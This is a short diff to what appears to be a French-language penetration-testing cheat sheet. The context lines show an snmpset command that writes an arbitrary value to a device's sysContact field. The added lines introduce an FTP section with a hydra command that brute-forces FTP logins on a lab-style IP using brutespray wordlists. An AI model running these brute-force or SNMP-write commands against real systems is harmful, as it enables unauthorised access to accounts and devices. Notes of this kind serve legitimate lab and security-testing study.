@@ -26,3 +26,8 @@ Ecrire:
 ```
 snmpset -v 1 -c <COMMUNITY> <IP> system.sysContact.0 s <ARBITRARY_STRING>
 ```
+
+### FTP
+```
+hydra -s 21 -L Bruteforce/brutespray/wordlist/ftp/user -P /Bruteforce/brutespray/wordlist/ftp/password ftp://10.11.1.8
+```
